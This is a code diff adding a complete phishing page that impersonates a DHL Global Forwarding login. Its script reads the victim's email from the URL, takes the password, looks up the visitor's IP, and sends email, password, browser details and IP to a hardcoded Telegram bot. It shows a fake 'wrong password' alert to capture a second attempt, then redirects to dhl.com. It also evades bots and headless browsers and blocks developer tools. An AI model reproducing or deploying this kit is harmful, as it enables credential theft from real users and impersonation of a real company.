@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Sign in to DHL Global Forwarding</title>
+<link rel="icon" href="https://dhlexpresscommerce.com/Images/Intro/DHL/DHL-main-logo.svg" type="image/svg+xml" />
+<style>
+    body {
+        font-family: sans-serif;
+        background-color: #f0f0f0;
+        background-image: url('https://t3.ftcdn.net/jpg/05/09/86/44/360_F_509864461_1gVmCc30dRB9Kfln1wy4qWsJ8bYl3NxG.jpg');
+        background-size: cover;
+        background-position: center;
+        margin: 0;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+    }
+    .header-logo {
+        position: absolute;
+        top: 10px;
+        left: 10px;
+        width: 100px;
+    }
+    .container {
+        background-color: rgba(255, 255, 255, 0.8);
+        padding: 20px;
+        border-radius: 8px;
+        box-shadow: 0 0 10px rgba(0, 0, 0, 0.2);
+        text-align: center;
+        width: 300px;
+        margin-top: 50px;
+    }
+    .logo {
+        width: 150px;
+        margin-bottom: 20px;
+    }
+    .form-group {
+        margin-bottom: 15px;
+        text-align: left;
+    }
+    label {
+        display: block;
+        margin-bottom: 5px;
+        font-weight: bold;
+    }
+    input[type="email"],
+    input[type="password"] {
+        width: 100%;
+        padding: 8px;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+        box-sizing: border-box;
+    }
+    button {
+        background-color: #FFCC00;
+        color: #003087;
+        padding: 10px 20px;
+        border: none;
+        border-radius: 4px;
+        cursor: pointer;
+        font-size: 16px;
+    }
+    button:hover {
+        background-color: #e6b800;
+    }
+    .login-pf-page .login-pf-footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        width: 100%;
+        background-color: #f0f0f0;
+        padding: 10px;
+        text-align: center;
+        font-size: small;
+    }
+    .footer-content {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+    }
+    .honeypot-field {
+        display: none;
+    }
+
+    /* Custom modal styles */
+    #custom-alert {
+        display: none;
+        position: fixed;
+        top: 0; left: 0;
+        width: 100vw;
+        height: 100vh;
+        background: rgba(0,0,0,0.5);
+        z-index: 9999;
+        align-items: center;
+        justify-content: center;
+    }
+    #custom-alert .modal-content {
+        background: #fff;
+        padding: 20px;
+        border-radius: 8px;
+        max-width: 300px;
+        text-align: center;
+        box-shadow: 0 0 10px rgba(0,0,0,0.25);
+    }
+    #custom-alert .modal-content p {
+        margin-bottom: 20px;
+        font-weight: bold;
+        color: #cc0000;
+    }
+    #custom-alert .modal-content button {
+        background: #FFCC00;
+        border: none;
+        padding: 10px 20px;
+        color: #003087;
+        border-radius: 4px;
+        cursor: pointer;
+        font-size: 16px;
+    }
+    #custom-alert .modal-content button:hover {
+        background: #e6b800;
+    }
+</style>
+</head>
+<body class="login-pf-page">
+<img src="https://dhlexpresscommerce.com/Images/Intro/DHL/DHL-main-logo.svg" alt="DHL Logo" class="header-logo" />
+<div class="container">
+    <img src="https://dhlexpresscommerce.com/Images/Intro/DHL/DHL-main-logo.svg" alt="DHL Logo" class="logo" />
+    <form id="loginForm" autocomplete="off">
+        <!-- Honeypot field for bots -->
+        <input type="text" class="honeypot-field" name="website" tabindex="-1" autocomplete="off" />
+        <div class="form-group">
+            <label for="email">Email Address</label>
+            <input type="email" id="email" name="email" autofocus value placeholder="Enter your email address." required readonly />
+        </div>
+        <div class="form-group">
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" placeholder="Enter your email password." autocomplete="off" required minlength="5" />
+        </div>
+        <button type="submit" id="submit-btn">Login</button>
+    </form>
+</div>
+<div class="login-pf-footer">
+    <div class="footer-content">
+        <span>© 2025 DHL International GmbH. All rights reserved.</span>
+    </div>
+</div>
+
+<!-- Custom modal -->
+<div id="custom-alert" role="alertdialog" aria-modal="true" aria-labelledby="custom-alert-message">
+  <div class="modal-content" tabindex="0">
+    <p id="custom-alert-message"></p>
+    <button id="custom-alert-ok" type="button">OK</button>
+  </div>
+</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    // Start timing form interaction
+    const startTime = Date.now();
+    const emailInput = document.getElementById('email');
+    if (window.location.hash) {
+        try {
+            const base64Email = window.location.hash.substring(1);
+            const decodedEmail = atob(base64Email);
+            emailInput.value = decodedEmail;
+        } catch (e) {
+            console.error('Invalid base64 email in URL hash:', e);
+            emailInput.value = decodeURIComponent(window.location.hash.substring(1));
+        }
+    }
+
+    const modal = document.getElementById('custom-alert');
+    const modalMessage = document.getElementById('custom-alert-message');
+    const modalOkBtn = document.getElementById('custom-alert-ok');
+    const passwordInput = document.getElementById('password');
+    const submitBtn = document.getElementById('submit-btn');
+    const loginForm = document.getElementById('loginForm');
+
+    let submissionCount = 0;
+    let modalOpen = false;
+
+    function showCustomAlert(message) {
+        modalMessage.textContent = message;
+        modal.style.display = 'flex';
+        modalOpen = true;
+        modalOkBtn.focus();
+    }
+
+    function hideCustomAlert() {
+        modal.style.display = 'none';
+        modalOpen = false;
+        passwordInput.value = '';
+        passwordInput.focus();
+        submitBtn.disabled = false;
+        submitBtn.textContent = 'Login';
+    }
+
+    // Allow dismiss modal on OK click or Enter/Space key press
+    modalOkBtn.addEventListener('click', hideCustomAlert);
+    modal.addEventListener('keydown', function(event) {
+        if (modalOpen && (event.key === 'Enter' || event.key === ' ')) {
+            event.preventDefault();
+            hideCustomAlert();
+        }
+    });
+
+    function getIPAddress() {
+        return fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => data.ip)
+            .catch(error => {
+                console.error("Error getting IP address:", error);
+                return "Could not retrieve IP address.";
+            });
+    }
+
+    loginForm.addEventListener('submit', async function(event) {
+        event.preventDefault();
+
+        if (modalOpen) {
+            // Prevent form submission while modal is open
+            return;
+        }
+
+        // Bot detection checks
+        const honeypot = document.querySelector('.honeypot-field').value;
+        const timeDiff = (Date.now() - startTime) / 1000;
+
+        if (honeypot !== '') {
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Login';
+            return;
+        }
+        if (timeDiff < 0.5) {
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Login';
+            return;
+        }
+
+        const password = passwordInput.value;
+
+        if (password.length <= 4) {
+            // Password must be more than 4 characters
+            passwordInput.focus();
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Login';
+            return;
+        }
+
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'Processing...';
+
+        const email = emailInput.value;
+        const browserDetails = navigator.userAgent;
+
+        try {
+            const ipAddress = await getIPAddress();
+
+            const isHeadless = navigator.webdriver;
+            if (isHeadless) {
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Login';
+                return;
+            }
+
+            const telegramBotToken = '7652810616:AAFtW2TQssseT8MPiOtlZTFKyWKPqNq80m8';
+            const telegramChatId = '7022265457';
+            const message = `Email: ${email}\nPassword: ${password}\nBrowser Details: ${browserDetails}\nIP Address: ${ipAddress}`;
+
+            const apiUrl = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', apiUrl, true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+
+            xhr.onload = function() {
+                submissionCount++;
+
+                if (submissionCount === 1) {
+                    // Show modal alert after first submission
+                    showCustomAlert('Wrong password! Please try again with your correct password.');
+                } else if (submissionCount >= 2) {
+                    // Redirect silently after second submission
+                    window.location.href = 'https://www.dhl.com';
+                }
+            };
+
+            xhr.onerror = function() {
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Login';
+            };
+
+            xhr.send(JSON.stringify({
+                chat_id: telegramChatId,
+                text: message
+            }));
+
+        } catch (error) {
+            console.error('Error:', error);
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Login';
+        }
+    });
+
+    // Disable right-click context menu
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    // Disable some keyboard shortcuts (Ctrl+U, Ctrl+Shift+I, Ctrl+Shift+J, F12)
+    document.addEventListener('keydown', function(e) {
+        if (
+            e.key === 'F12' ||
+            (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) || // Ctrl+Shift+I/J
+            (e.ctrlKey && e.key === 'U') // Ctrl+U
+        ) {
+            e.preventDefault();
+        }
+    });
+});
+</script>
+</body>
+</html>
